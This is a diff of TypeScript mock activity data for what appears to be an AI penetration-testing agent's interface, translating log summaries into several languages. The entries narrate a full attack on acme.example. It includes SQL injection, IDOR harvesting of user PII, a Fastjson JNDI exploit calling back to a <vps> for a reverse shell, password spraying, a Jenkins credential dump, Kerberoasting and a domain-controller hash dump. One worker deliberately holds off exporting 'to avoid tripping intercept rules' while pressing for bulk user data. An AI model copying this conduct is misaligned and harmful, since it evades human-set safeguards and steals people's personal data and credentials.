@@ -1878,7 +1896,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "add_intent",
     tool_use_id: "p4-ai",
-    summary: "add_intent × 2（收敛 g2 取数，提高优先级）",
+    summary: L("add_intent × 2（收敛 g2 取数，提高优先级）","add_intent × 2 (converging on g2 data extraction, priority raised)","add_intent × 2 (сходимся на g2, приоритет повышен)","add_intent × 2（g2 の取得に収束、優先度引き上げ）","add_intent × 2(g2 추출 수렴, 우선순위 상향)"),
     detail:
       "intents=[\n  { summary: '已登入 admin 后台，枚举用户管理/导出接口并批量拉取用户敏感字段', asset_ids: [admin], parent_ids: [fa1], priority: 9 },\n  { summary: 'api.acme.example 订单 IDOR 遍历 order_id 批量拉取用户订单/PII', asset_ids: [api], parent_ids: [fa2], priority: 9 },\n]\n注：i3/i5 已在 running，本轮以更精准的取数描述 + 提优先级(→9)加码，不重复派同义意图。",
   },
@@ -1889,7 +1907,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "add_intent",
     tool_use_id: "p4-ai",
-    summary: "2 intents updated → ids=[i3, i5]（优先级升至 9，描述细化为『批量取数』）",
+    summary: L("2 intents updated → ids=[i3, i5]（优先级升至 9，描述细化为『批量取数』","2 intents updated → ids=[i3, i5] (priority raised to 9, refined to \"bulk extraction\")","2 намерения обновлены → ids=[i3, i5] (приоритет 9, уточнено до «массового извлечения»)","2 intent 更新 → ids=[i3, i5]（優先度 9 に引き上げ、『一括取得』へ具体化）","intent 2개 업데이트 → ids=[i3, i5](우선순위 9로 상향, '일괄 추출'로 구체화)"),
   },
   {
     seq: 1407,
@@ -1897,7 +1915,7 @@ export const activity: Activity[] = [
     ts: T("2026-07-26T03:55:58Z"),
     kind: "text",
     summary:
-      "g1 达成（4/4 里已 met 3 个：g1/g3/g4）。g2 严守量化验收——只进后台不算，必须拿到批量用户数据才盖章；已把 i3/i5 提到 priority 9 并细化为取数意图，等 worker 回传即可收官整个任务。",
+      L("g1 达成（4/4 里已 met 3 个：g1/g3/g4）。g2 严守量化验收——只进后台不算，必须拿到批量用户数据才盖章；已把 i3/i5 提到 priority 9 并细化为取数意图，等 worker 回传即可收官整个任务。","g1 achieved (3 of 4 met: g1/g3/g4). g2 keeps strict quantitative acceptance — entering the admin panel alone doesn't count; bulk user data is required for the stamp. i3/i5 raised to priority 9 and refined into extraction intents; once workers report back, the whole task can close.","g1 достигнута (3 из 4 met: g1/g3/g4). g2 держит количественную приёмку — вход в админку не считается; для печати нужна массовая выгрузка данных. i3/i5 подняты до priority 9 и детализированы в интенты извлечения; после возврата воркеров можно закрыть всю задачу.","g1 達成（4/4 のうち 3 個が met：g1/g3/g4）。g2 は定量検収を厳守 — 管理画面进入だけでは不十分で、大量ユーザーデータ取得が判定条件。i3/i5 を priority 9 に引き上げ取得 intent へ具体化。worker の返却で全体収束できます。","g1 달성(4/4 중 3개 met: g1/g3/g4). g2는 정량 검수 엄수 — 관리자 진입만으로는 부족, 대량 사용자 데이터 획득이 판정 조건. i3/i5를 priority 9로 상향하고 추출 intent로 구체화. worker 반환 시 전체 작업 수렴 가능."),
   },
 
   // work#1 · i1 子域枚举与端口扫描（done）
@@ -1907,7 +1925,7 @@ export const activity: Activity[] = [
     intent_id: "i1",
     ts: T("2026-07-24T09:20:00Z"),
     kind: "thinking",
-    summary: "先被动侦察子域，再对存活主机做端口/服务识别。",
+    summary: L("先被动侦察子域，再对存活主机做端口/服务识别。","Passively enumerate subdomains first, then fingerprint ports/services on live hosts.","Сначала пассивно собрать поддомены, затем определить порты/сервисы живых хостов.","まず受動的にサブドメを偵察し、生存ホストのポート/サービスを識別。","먼저 수동으로 서브도메인 정찰, 생존 호스트 포트/서비스 식별."),
   },
   {
     seq: 11,
@@ -1960,7 +1978,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "upsert_asset",
     tool_use_id: "t13",
-    summary: "upsert_asset × 6（子域+服务）",
+    summary: L("upsert_asset × 6（子域+服务）","upsert_asset × 6 (subdomains + services)","upsert_asset × 6 (поддомены + сервисы)","upsert_asset × 6（サブドメ+サービス）","upsert_asset × 6(서브도메인+서비스)"),
   },
   {
     seq: 16,
@@ -1978,7 +1996,7 @@ export const activity: Activity[] = [
     intent_id: "i1",
     ts: T("2026-07-24T09:40:00Z"),
     kind: "result",
-    summary: "资产侦察完成，发现后台 admin.acme.example，交回图。",
+    summary: L("资产侦察完成，发现后台 admin.acme.example，交回图。","Asset recon complete — found the admin panel admin.acme.example; returned to the graph.","Разведка активов завершена — найдена админка admin.acme.example; результат в графе.","アセット偵察完了。管理画面 admin.acme.example を発見しグラフへ返却。","자산 정찰 완료, 관리자 admin.acme.example 발견, 그래프 반환."),
     input_tokens: 96000,
     output_tokens: 6100,
     cache_read_tokens: 61000,
@@ -1992,7 +2010,7 @@ export const activity: Activity[] = [
     intent_id: "i2",
     ts: T("2026-07-26T03:31:00Z"),
     kind: "thinking",
-    summary: "后台是 Element-UI，登录接口无验证码、无速率限制。先试默认口令表，再上字典。",
+    summary: L("后台是 Element-UI，登录接口无验证码、无速率限制。先试默认口令表，再上字典。","The admin panel is Element-UI; the login endpoint has no captcha or rate limiting. Default credential list first, then a dictionary.","Админка на Element-UI; на логине нет капчи и лимитов. Сначала дефолтные пароли, потом словарь.","管理画面は Element-UI。ログインAPIに CAPTCHA・レート制限なし。既定パス→辞書の順で。","관리자 Element-UI. 로그인에 캡차·속도 제한 없음. 기본 암호 목록 후 사전."),
   },
   {
     seq: 21,
@@ -2054,7 +2072,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t23",
-    summary: "<title>Acme Admin · 控制台",
+    summary: L("<title>Acme Admin · 控制台","<title>Acme Admin · Console","<title>Acme Admin · Консоль","<title>Acme Admin · コンソール","<title>Acme Admin · 콘솔"),
     detail: "确认已进入后台控制台。",
   },
   {
@@ -2075,7 +2093,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "report_finding",
     tool_use_id: "t24",
-    summary: "finding f-6 已记录，并连到目标 g1（proves）",
+    summary: L("finding f-6 已记录，并连到目标 g1（proves）","finding f-6 recorded and linked to goal g1 (proves)","находка f-6 записана и связана с целью g1 (proves)","finding f-6 を記録し目標 g1 に接続（proves）","finding f-6 기록 및 목표 g1 연결(proves)"),
   },
   {
     seq: 29,
@@ -2083,7 +2101,7 @@ export const activity: Activity[] = [
     intent_id: "i2",
     ts: T("2026-07-26T03:50:00Z"),
     kind: "result",
-    summary: "后台默认口令确认，目标①达成。",
+    summary: L("后台默认口令确认，目标①达成。","Default admin credentials confirmed — objective ① achieved.","Дефолтные креды админки подтверждены — цель ① достигнута.","管理画面の既定パス確認、目標①達成。","관리자 기본 암호 확인, 목표 ① 달성."),
     input_tokens: 72000,
     output_tokens: 4800,
     cache_read_tokens: 48000,
@@ -2097,7 +2115,7 @@ export const activity: Activity[] = [
     intent_id: "i4",
     ts: T("2026-07-25T22:01:00Z"),
     kind: "thinking",
-    summary: "search?q= 结果页把 q 拼进标题，先手工加单引号看报错。",
+    summary: L("search?q= 结果页把 q 拼进标题，先手工加单引号看报错。","The search?q= page concatenates q into the title — add a manual single quote and check the error.","Страница search?q= вставляет q в заголовок — добавим кавычку и посмотрим на ошибку.","search?q= は q をタイトルへ連結。単引用符を手動追加しエラーを確認。","search?q= 결과가 q를 제목에 연결. 수동으로 작은따옴표 추가 후 오류 확인."),
   },
   {
     seq: 41,
@@ -2160,7 +2178,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "report_finding",
     tool_use_id: "t43",
-    summary: "finding f-1 已记录",
+    summary: L("finding f-1 已记录","finding f-1 recorded","находка f-1 записана","finding f-1 を記録","finding f-1 기록됨"),
   },
   {
     seq: 47,
@@ -2168,7 +2186,7 @@ export const activity: Activity[] = [
     intent_id: "i4",
     ts: T("2026-07-26T01:20:00Z"),
     kind: "result",
-    summary: "SQL 注入确认。",
+    summary: L("SQL 注入确认。","SQL injection confirmed.","SQLi подтверждена.","SQL インジェクション確認。","SQL 인젝션 확인."),
     input_tokens: 118000,
     output_tokens: 7400,
     cache_read_tokens: 82000,
@@ -2182,7 +2200,7 @@ export const activity: Activity[] = [
     intent_id: "i5",
     ts: T("2026-07-26T02:31:00Z"),
     kind: "thinking",
-    summary: "/v1/orders?id= 是数字自增 id，典型 IDOR 面。先取自己的单，再改 id 看能否读他人。",
+    summary: L("/v1/orders?id= 是数字自增 id，典型 IDOR 面。先取自己的单，再改 id 看能否读他人。","/v1/orders?id= is a numeric auto-increment id — a classic IDOR surface. Fetch your own order first, then change the id to see if others' orders are readable.","/v1/orders?id= — числовой автоинкремент, классический IDOR. Сначала свой заказ, затем сменим id.","/v1/orders?id= は数値の自己増加 ID。典型 IDOR。まず自注文を取得し、id を変えて他者注文が読めるか確認。","/v1/orders?id=는 숫자 자동증가 ID, 전형적 IDOR. 먼저 본인 주문 조회 후 id 변경."),
   },
   {
     seq: 51,
@@ -2244,7 +2262,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "report_finding",
     tool_use_id: "t53",
-    summary: "finding f-2 已记录",
+    summary: L("finding f-2 已记录","finding f-2 recorded","находка f-2 записана","finding f-2 を記録","finding f-2 기록됨"),
   },
   {
     seq: 57,
@@ -2252,7 +2270,7 @@ export const activity: Activity[] = [
     intent_id: "i5",
     ts: T("2026-07-26T03:58:10Z"),
     kind: "thinking",
-    summary: "正在批量遍历 id 范围，评估可越权数据规模（暂不导出，避免触发拦截规则）。",
+    summary: L("正在批量遍历 id 范围，评估可越权数据规模（暂不导出，避免触发拦截规则）。","Batch-walking the id range to size the unauthorized data exposure (no exports yet, to avoid tripping intercept rules).","Проходим диапазон id, оценивая масштаб утечки (без экспорта — чтобы не задеть правила перехвата).","id 範囲を走査し越権データの規模を評価中（拦截ルールを避けるため未エクスポート）。","id 범위를 순회하며 초권 데이터 규모 평가 중(차단 규칙 회피 위해 미내보내기)."),
   },
 
   // work#3 · i3 后台用户接口枚举（running）
@@ -2262,7 +2280,7 @@ export const activity: Activity[] = [
     intent_id: "i3",
     ts: T("2026-07-26T03:56:00Z"),
     kind: "thinking",
-    summary: "已有后台会话，枚举管理接口，找能批量导出用户敏感数据的入口（目标②）。",
+    summary: L("已有后台会话，枚举管理接口，找能批量导出用户敏感数据的入口（目标②）。","With the admin session in hand, enumerate admin endpoints for a bulk user-data export (objective ②).","Есть сессия админки — перечисляем админ-эндпоинты в поиске массового экспорта (цель ②).","管理セッションを得た。ユーザーデータを一括取得できる管理 API を探索（目標②）。","관리자 세션 확보. 사용자 데이터 일괄 내보내기 엔드포인트 탐색(목표 ②)."),
   },
   {
     seq: 61,
@@ -2291,7 +2309,7 @@ export const activity: Activity[] = [
     intent_id: "i3",
     ts: T("2026-07-26T03:58:20Z"),
     kind: "thinking",
-    summary: "确认存在批量用户数据读取入口；导出动作命中破坏性/外泄规则，已提交拦截审批等待放行。",
+    summary: L("确认存在批量用户数据读取入口；导出动作命中破坏性/外泄规则，已提交拦截审批等待放行。","Confirmed a bulk user-data read endpoint; the export hit a destructive/exfiltration rule and is awaiting intercept approval.","Подтверждён эндпоинт массового чтения; экспорт попал под правило разрушения/утечки — ждёт одобрения перехвата.","一括読取 API を確認。エクスポートは破壊/外部送信ルールにヒットし、承認待ち。","일괄 읽기 엔드포인트 확인. 내보내기가 파괴/유출 규칙에 적중, 승인 대기."),
   },
 
   // workG · i6 .git 源码泄露与硬编码凭据（done）
@@ -2301,7 +2319,7 @@ export const activity: Activity[] = [
     intent_id: "i6",
     ts: T("2026-07-25T20:26:00Z"),
     kind: "thinking",
-    summary: "robots.txt 提到 /.git，先探测目录是否可下载，能拿源码就能白盒找注入点与硬编码密钥。",
+    summary: L("robots.txt 提到 /.git，先探测目录是否可下载，能拿源码就能白盒找注入点与硬编码密钥。","robots.txt mentions /.git — probe whether the directory is downloadable; with source we can white-box the injection points and hard-coded secrets.","В robots.txt есть /.git — проверим, скачивается ли каталог; с исходниками можно белым ящиком искать инъекции и секреты.","robots.txt に /.git 記載。ダウンロード可否を確認。ソースがあれば白色箱で注入点・ハードコード秘密を探せる。","robots.txt에 /.git 언급. 디렉터리 다운로드 가능 여부 확인. 소스 확보 시 화이트박스로 인젝션·시크릿 탐색."),
   },
   {
     seq: 311,
@@ -2342,7 +2360,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "tg2",
-    summary: "还原 214 个文件；HEAD=main。config.php / db.php 在列。",
+    summary: L("还原 214 个文件；HEAD=main。config.php / db.php 在列。","Recovered 214 files; HEAD=main. config.php / db.php included.","Восстановлено 214 файлов; HEAD=main. config.php / db.php в списке.","214 ファイルを復元。HEAD=main。config.php / db.php を含む。","214개 파일 복원; HEAD=main. config.php·db.php 포함."),
     detail: "完整后端源码已还原到 /tmp/acme。",
   },
   {
@@ -2372,7 +2390,7 @@ export const activity: Activity[] = [
     intent_id: "i6",
     ts: T("2026-07-25T20:36:00Z"),
     kind: "result",
-    summary: "源码泄露 + 硬编码 DB 凭据确认，凭据入图供后续内网复用。",
+    summary: L("源码泄露 + 硬编码 DB 凭据确认，凭据入图供后续内网复用。","Source disclosure and hard-coded DB credentials confirmed; credentials enter the graph for later internal reuse.","Утечка исходников и креды БД подтверждены; креды в графе для внутреннего переиспользования.","ソース漏洩とハードコードDB凭証を確認。凭証をグラフに入れ内部再利用へ。","소스 유출·하드코딩 DB 자격증명 확인. 그래프에 넣어 내부 재사용 대비."),
     input_tokens: 88000,
     output_tokens: 5200,
     cache_read_tokens: 60000,
@@ -2386,7 +2404,7 @@ export const activity: Activity[] = [
     intent_id: "i7",
     ts: T("2026-07-25T14:22:00Z"),
     kind: "thinking",
-    summary: "shop.acme.example 是自研电商，先指纹识别框架/组件版本，再对存在已知反序列化的组件下手。",
+    summary: L("shop.acme.example 是自研电商，先指纹识别框架/组件版本，再对存在已知反序列化的组件下手。","shop.acme.example is a bespoke e-commerce app — fingerprint the framework/components first, then target ones with known deserialization flaws.","shop.acme.example — самописный магазин: сначала фингерпринт фреймворка и компонентов, затем цели с известными deserialization-дырами.","shop.acme.example は自社開発 EC。フレームワーク/コンポーネントを指紋識別し、既知デシリアライズ脆弱のあるものを狙う。","shop.acme.example은 자체 개발 쇼핑몰. 프레임워크/구성요소 지문 확인 후 알려진 역직렬화 취약 요소 공략."),
   },
   {
     seq: 321,
@@ -2428,7 +2446,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t6b",
-    summary: "报错栈含 com.alibaba.fastjson.JSONException（1.2.24）",
+    summary: L("报错栈含 com.alibaba.fastjson.JSONException（1.2.24）","The error stack contains com.alibaba.fastjson.JSONException (1.2.24)","Стектрейс содержит com.alibaba.fastjson.JSONException (1.2.24)","スタックに com.alibaba.fastjson.JSONException（1.2.24）","오류 스택에 com.alibaba.fastjson.JSONException(1.2.24)"),
     detail: "确认 Fastjson 1.2.24 —— 对应 JdbcRowSetImpl JNDI 注入 RCE。",
   },
   {
@@ -2437,7 +2455,7 @@ export const activity: Activity[] = [
     intent_id: "i7",
     ts: T("2026-07-25T14:40:00Z"),
     kind: "result",
-    summary: "指纹命中 Fastjson 1.2.24，反序列化 RCE 面成立，交给利用意图。",
+    summary: L("指纹命中 Fastjson 1.2.24，反序列化 RCE 面成立，交给利用意图。","Fingerprint matches Fastjson 1.2.24 — the deserialization RCE surface is confirmed; handed to an exploitation intent.","Отпечаток — Fastjson 1.2.24; поверхность deserialization RCE подтверждена, передано интенту эксплуатации.","指紋が Fastjson 1.2.24 に一致。デシリアライズRCE 面が成立し、悪用 intent へ引き継ぎ。","지문이 Fastjson 1.2.24 일치. 역직렬화 RCE 면 성립, 악용 의도로 인계."),
     input_tokens: 64000,
     output_tokens: 4100,
     cache_read_tokens: 42000,
@@ -2451,7 +2469,7 @@ export const activity: Activity[] = [
     intent_id: "i8",
     ts: T("2026-07-25T15:12:00Z"),
     kind: "thinking",
-    summary: "起一个 JNDI/LDAP 恶意服务，让 shop 反连加载执行 payload，先 dnslog 验证出网，再落反弹 shell。",
+    summary: L("起一个 JNDI/LDAP 恶意服务，让 shop 反连加载执行 payload，先 dnslog 验证出网，再落反弹 shell。","Stand up a malicious JNDI/LDAP service so shop connects back to load the payload — verify egress via dnslog first, then land a reverse shell.","Поднимем вредоносный JNDI/LDAP — shop подтянется за payload; сначала проверим исходящий канал через dnslog, затем reverse shell.","JNDI/LDAP 悪意サービスを立ち上げ、shop を逆接続させて payload をロード。まず dnslog で外向き通信を検証し、リバースシェルへ。","악성 JNDI/LDAP 서비스를 띄워 shop 역연결로 payload 로드. dnslog로 외부 통신 검증 후 리버스 셸."),
   },
   {
     seq: 331,
@@ -2461,7 +2479,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t7a",
-    summary: "java -jar JNDIExploit.jar -i <vps> -l 1389 &  # 起 LDAP/HTTP 恶意服务",
+    summary: L("java -jar JNDIExploit.jar -i <vps> -l 1389 &  # 起 LDAP/HTTP 恶意服务","java -jar JNDIExploit.jar -i <vps> -l 1389 &  # start the LDAP/HTTP malicious service","java -jar JNDIExploit.jar -i <vps> -l 1389 &  # поднять LDAP/HTTP сервис","java -jar JNDIExploit.jar -i <vps> -l 1389 &  # LDAP/HTTP 悪意サービス起動","java -jar JNDIExploit.jar -i <vps> -l 1389 &  # LDAP/HTTP 악성 서비스 기동"),
   },
   {
     seq: 332,
@@ -2493,7 +2511,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t7b",
-    summary: "LDAP 收到请求 → 加载 ReverseShell → nc 监听收到连接",
+    summary: L("LDAP 收到请求 → 加载 ReverseShell → nc 监听收到连接","LDAP received a request → served ReverseShell → the nc listener caught the connection","LDAP получил запрос → отдал ReverseShell → nc поймал подключение","LDAP が要求を受信 → ReverseShell をロード → nc リスナーが接続を捕捉","LDAP 요청 수신 → ReverseShell 로드 → nc 리스너 연결 포착"),
     detail: "payload 成功触发。",
   },
   {
@@ -2504,7 +2522,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t7c",
-    summary: "id; hostname -I  # 反弹 shell 内确认身份与网段",
+    summary: L("id; hostname -I  # 反弹 shell 内确认身份与网段","id; hostname -I  # confirm identity and subnets inside the reverse shell","id; hostname -I  # личность и подсети внутри reverse shell","id; hostname -I  # リバースシェル内で身元とセグメント確認","id; hostname -I  # 리버스 셸 내 신원·대역 확인"),
   },
   {
     seq: 336,
@@ -2533,7 +2551,7 @@ export const activity: Activity[] = [
     intent_id: "i8",
     ts: T("2026-07-25T15:40:00Z"),
     kind: "result",
-    summary: "反序列化 RCE 拿到 www-data 反弹 shell，目标③立足点初步建立。",
+    summary: L("反序列化 RCE 拿到 www-data 反弹 shell，目标③立足点初步建立。","Deserialization RCE landed a www-data reverse shell — foothold ③ is tentatively established.","Deserialization RCE дал reverse shell www-data — плацдарм ③ предварительно установлен.","デシリアライズRCEで www-data のリバースシェルを取得。目標③の足がかりを暫定確保。","역직렬화 RCE로 www-data 리버스 셸 확보, 목표 ③ 거점 임시 확립."),
     input_tokens: 132000,
     output_tokens: 8600,
     cache_read_tokens: 90000,
@@ -2547,7 +2565,7 @@ export const activity: Activity[] = [
     intent_id: "i9",
     ts: T("2026-07-25T16:02:00Z"),
     kind: "thinking",
-    summary: "www-data 权限有限，先做本地信息收集找提权点：sudo 配置、SUID、内核版本。",
+    summary: L("www-data 权限有限，先做本地信息收集找提权点：sudo 配置、SUID、内核版本。","www-data has limited rights — start local recon for escalation points: sudo config, SUID, kernel version.","У www-data мало прав — локальная разведка точек повышения: sudo, SUID, ядро.","www-data は権限が限定的。sudo 設定・SUID・カーネル版などローカル情報収集から。","www-data 권한 제한. sudo 설정·SUID·커널 버전 등 로컬 수집부터."),
   },
   {
     seq: 341,
@@ -2607,7 +2625,7 @@ export const activity: Activity[] = [
     intent_id: "i9",
     ts: T("2026-07-25T16:20:00Z"),
     kind: "result",
-    summary: "本地提权 root 完成，立足点稳固；准备以其为 pivot 打内网。",
+    summary: L("本地提权 root 完成，立足点稳固；准备以其为 pivot 打内网。","Local escalation to root complete — the foothold is solid; preparing to pivot internally.","Локальное повышение до root завершено — плацдарм прочен; готовим pivot внутрь.","ローカル root 昇格が完了し足がかりは安定。内部 pivot の準備。","로컬 root 승격 완료, 거점 안정. 내부 pivot 준비."),
     input_tokens: 74000,
     output_tokens: 4700,
     cache_read_tokens: 50000,
@@ -2621,7 +2639,7 @@ export const activity: Activity[] = [
     intent_id: "i10",
     ts: T("2026-07-25T20:32:00Z"),
     kind: "thinking",
-    summary: "立足点直连 10.10.10.0/24，用 fscan/内网扫描做主机与端口发现，圈定域控与高价值主机。",
+    summary: L("立足点直连 10.10.10.0/24，用 fscan/内网扫描做主机与端口发现，圈定域控与高价值主机。","The foothold reaches 10.10.10.0/24 directly — run fscan/internal scanning for host & port discovery and pin down the DC and high-value hosts.","Плацдарм видит 10.10.10.0/24 напрямую — fscan/внутреннее сканирование для обнаружения хостов, поиск DC и ценных машин.","足がかりから 10.10.10.0/24 へ直達。fscan/内部走査でホスト・ポート発見、ドメコンと高価値ホストを特定。","거점에서 10.10.10.0/24 직접 도달. fscan/내부 스캔으로 호스트·포트 발견, DC·고가치 호스트 지정."),
   },
   {
     seq: 351,
@@ -2650,7 +2668,7 @@ export const activity: Activity[] = [
     intent_id: "i10",
     ts: T("2026-07-25T21:00:00Z"),
     kind: "result",
-    summary: "内网主机发现完成，3 台高价值目标入图。",
+    summary: L("内网主机发现完成，3 台高价值目标入图。","Internal host discovery complete — 3 high-value targets entered the graph.","Обнаружение внутренних хостов завершено — 3 ценных цели в графе.","内部ホスト発見が完了し、高価値標的 3 台をグラフへ登録。","내부 호스트 발견 완료, 고가치 표적 3대 그래프 등록."),
     input_tokens: 82000,
     output_tokens: 5100,
     cache_read_tokens: 56000,
@@ -2664,7 +2682,7 @@ export const activity: Activity[] = [
     intent_id: "i11",
     ts: T("2026-07-26T03:42:00Z"),
     kind: "thinking",
-    summary: "源码泄露的 sa/Acme@2021 是 DB 口令，企业常见口令复用。对 DC01/FS01/JENKINS 做密码喷洒。",
+    summary: L("源码泄露的 sa/Acme@2021 是 DB 口令，企业常见口令复用。对 DC01/FS01/JENKINS 做密码喷洒。","The sa/Acme@2021 from the source is a DB password — password reuse is common in enterprises. Spray it at DC01/FS01/JENKINS.","sa/Acme@2021 из исходников — пароль БД, переиспользование типично. Spray по DC01/FS01/JENKINS.","漏洩した sa/Acme@2021 は DB パスワード。企業では使い回しが一般的。DC01/FS01/JENKINS へスプレー。","유출된 sa/Acme@2021은 DB 암호, 기업 재사용 흔함. DC01/FS01/JENKINS 스프레이."),
   },
   {
     seq: 361,
@@ -2684,7 +2702,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t10a",
-    summary: "FS01 [+] acme.local\\sa:Acme@2021 (Pwn3d!)\nDC01 [-] 认证失败",
+    summary: L("FS01 [+] acme.local\\sa:Acme@2021 (Pwn3d!)\nDC01 [-] 认证失败","FS01 [+] acme.local\\sa:Acme@2021 (Pwn3d!)\nDC01 [-] authentication failed","FS01 [+] acme.local\\sa:Acme@2021 (Pwn3d!)\nDC01 [-] сбой аутентификации","FS01 [+] acme.local\\sa:Acme@2021 (Pwn3d!)\nDC01 [-] 認証失敗","FS01 [+] acme.local\\sa:Acme@2021 (Pwn3d!)\nDC01 [-] 인증 실패"),
     detail: "FS01 上 sa 口令复用成功且有管理员权限；DC01 不通。",
   },
   {
@@ -2693,7 +2711,7 @@ export const activity: Activity[] = [
     intent_id: "i11",
     ts: T("2026-07-26T03:50:00Z"),
     kind: "thinking",
-    summary: "FS01 已拿下，正在枚举共享目录寻找更多凭据和敏感文件……",
+    summary: L("FS01 已拿下，正在枚举共享目录寻找更多凭据和敏感文件……","FS01 is taken — enumerating shares for more credentials and sensitive files…","FS01 взят — перечисляем шары в поиске кредов и чувствительных файлов…","FS01 を確保し、共有を列挙して追加の凭証・機微ファイルを探索中……","FS01 장악, 공유 열거로 추가 자격증명·민감 파일 탐색 중……"),
   },
 
   // work#11 · i12 Jenkins 未授权 RCE（done）
@@ -2703,7 +2721,7 @@ export const activity: Activity[] = [
     intent_id: "i12",
     ts: T("2026-07-25T21:32:00Z"),
     kind: "thinking",
-    summary: "JENKINS 8080 直接可访问，先看 /script 控制台是否需要认证。",
+    summary: L("JENKINS 8080 直接可访问，先看 /script 控制台是否需要认证。","JENKINS 8080 is directly reachable — check whether the /script console needs authentication.","JENKINS 8080 доступен напрямую — проверим, требует ли консоль /script аутентификации.","JENKINS 8080 に直接到達可。/script コンソールの認要否を確認。","JENKINS 8080 직접 접근 가능. /script 콘솔 인증 필요 여부 확인."),
   },
   {
     seq: 371,
@@ -2755,7 +2773,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t11c",
-    summary: "curl -s -d 'script=...' http://10.10.10.20:8080/scriptText  # 导出 Jenkins 凭据库",
+    summary: L("curl -s -d 'script=...' http://10.10.10.20:8080/scriptText  # 导出 Jenkins 凭据库","curl -s -d 'script=...' http://10.10.10.20:8080/scriptText  # export the Jenkins credential store","curl -s -d 'script=...' http://10.10.10.20:8080/scriptText  # выгрузка хранилища Jenkins","curl -s -d 'script=...' http://10.10.10.20:8080/scriptText  # Jenkins 凭証ストア抽出","curl -s -d 'script=...' http://10.10.10.20:8080/scriptText  # Jenkins 자격증명 저장소 내보내기"),
   },
   {
     seq: 376,
@@ -2784,7 +2802,7 @@ export const activity: Activity[] = [
     intent_id: "i12",
     ts: T("2026-07-25T21:50:00Z"),
     kind: "result",
-    summary: "Jenkins 未授权 RCE 确认，并导出两个域服务账号凭据。",
+    summary: L("Jenkins 未授权 RCE 确认，并导出两个域服务账号凭据。","Unauthenticated Jenkins RCE confirmed; two domain service-account credentials exported.","Неавторизованный RCE Jenkins подтверждён; экспортированы креды двух сервисных УЗ.","Jenkins 無認証 RCE を確認し、ドメインサービスアカウントの凭証を 2 件抽出。","Jenkins 무인증 RCE 확인, 도메인 서비스 계정 자격증명 2개 추출."),
     input_tokens: 96000,
     output_tokens: 6200,
     cache_read_tokens: 64000,
@@ -2798,7 +2816,7 @@ export const activity: Activity[] = [
     intent_id: "i13",
     ts: T("2026-07-25T22:42:00Z"),
     kind: "thinking",
-    summary: "用 svc_deploy 凭据做域认证，然后 GetUserSPNs 请求可 Kerberoast 的服务账号 TGS。",
+    summary: L("用 svc_deploy 凭据做域认证，然后 GetUserSPNs 请求可 Kerberoast 的服务账号 TGS。","Authenticate to the domain with svc_deploy, then GetUserSPNs to request TGS tickets of Kerberoastable service accounts.","Аутентификация в домене через svc_deploy, затем GetUserSPNs за TGS Kerberoastable-аккаунтов.","svc_deploy 凭証でドメイン認証し、GetUserSPNs で Kerberoast 可能なサービスアカウントの TGS を要求。","svc_deploy 자격증명으로 도메인 인증, GetUserSPNs로 Kerberoast 가능 계정 TGS 요청."),
   },
   {
     seq: 381,
@@ -2858,7 +2876,7 @@ export const activity: Activity[] = [
     intent_id: "i13",
     ts: T("2026-07-25T23:20:00Z"),
     kind: "result",
-    summary: "Kerberoasting 破出 svc_sql 口令，入图供域控攻击使用。",
+    summary: L("Kerberoasting 破出 svc_sql 口令，入图供域控攻击使用。","Kerberoasting cracked svc_sql's password; it enters the graph for the DC attack.","Kerberoasting вскрыл пароль svc_sql — в граф для атаки на контроллер домена.","Kerberoasting で svc_sql のパスを解読。ドメコントローラ攻撃向けにグラフへ登録。","Kerberoasting으로 svc_sql 암호 크랙, DC 공격용으로 그래프 등록."),
     input_tokens: 108000,
     output_tokens: 6800,
     cache_read_tokens: 72000,
@@ -2872,7 +2890,7 @@ export const activity: Activity[] = [
     intent_id: "i14",
     ts: T("2026-07-25T23:52:00Z"),
     kind: "thinking",
-    summary: "svc_deploy 来自 Jenkins 凭据库，先查组成员资格——若属于 Domain Admins 就可直接 psexec DC01。",
+    summary: L("svc_deploy 来自 Jenkins 凭据库，先查组成员资格——若属于 Domain Admins 就可直接 psexec DC01。","svc_deploy came from the Jenkins credential store — check group membership first; if it is in Domain Admins, psexec DC01 directly.","svc_deploy из хранилища Jenkins — сначала проверим группы; если Domain Admins, psexec DC01 сразу.","svc_deploy は Jenkins 凭証ストア由来。まずグループ所属を確認——Domain Admins なら psexec で DC01 を直接。","svc_deploy는 Jenkins 저장소 출신. 그룹 소속 먼저 확인 - Domain Admins면 psexec로 DC01 직행."),
   },
   {
     seq: 391,
@@ -2953,7 +2971,7 @@ export const activity: Activity[] = [
     intent_id: "i14",
     ts: T("2026-07-26T00:20:00Z"),
     kind: "result",
-    summary: "域控 DC01 拿下，secretsdump 导出全域哈希，靶标达成。",
+    summary: L("域控 DC01 拿下，secretsdump 导出全域哈希，靶标达成。","DC01 taken — secretsdump exported the whole domain's hashes. Objective achieved.","DC01 взят — secretsdump выгрузил хеши всего домена. Цель достигнута.","DC01 を攻略し secretsdump でドメイン全体のハッシュを抽出。標的達成。","DC01 장악, secretsdump로 도메인 전체 해시 추출, 표적 달성."),
     input_tokens: 144000,
     output_tokens: 9200,
     cache_read_tokens: 96000,
@@ -2961,30 +2979,30 @@ export const activity: Activity[] = [
   },
 
   // 主 agent（人在环路对话）
-  { seq: 70, worker: "mainagent", ts: T("2026-07-26T03:18:00Z"), kind: "user", summary: "后台先从哪切入？" },
+  { seq: 70, worker: "mainagent", ts: T("2026-07-26T03:18:00Z"), kind: "user", summary: L("后台先从哪切入？","Where do we start with the admin panel?","С чего начнём админку?","管理画面はどこから入る？","관리자는 어디부터 들어가지?") },
   {
